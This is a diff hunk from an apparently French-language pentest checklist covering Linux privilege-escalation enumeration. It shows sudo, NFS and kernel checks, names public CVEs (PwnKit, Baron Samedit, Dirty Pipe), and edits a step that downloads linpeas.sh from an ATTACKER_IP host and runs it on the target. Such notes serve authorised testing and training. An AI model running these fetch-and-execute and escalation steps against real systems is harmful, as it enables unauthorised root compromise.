@@ -257,7 +257,7 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] Services locaux :: ss -tulnp puis curl http://127.0.0.1:PORT (tunnel si besoin)
 - [ ] NFS et sudo :: cat /etc/exports (no_root_squash) ; sudo -l | grep -E 'LD_PRELOAD| env_keep'
 - [ ] Noyau, sudo, polkit :: uname -a ; sudo -V ; pkexec --version puis CVE publics (PwnKit, Baron Samedit, Dirty Pipe)
-- [ ] Automatisation :: curl http://ATTACKER_IP:8000/linpeas.sh | bash | tee linpeas.out et relire tout (lignes rouges et jaunes en premier)
+- [ ] Automatisation :: curl -fo /tmp/linpeas.sh http://ATTACKER_IP:8000/linpeas.sh && chmod +x /tmp/linpeas.sh ; puis /tmp/linpeas.sh | tee /tmp/linpeas.out et relire tout (lignes rouges et jaunes en premier)
 
 ### Privesc Windows {windows}
 
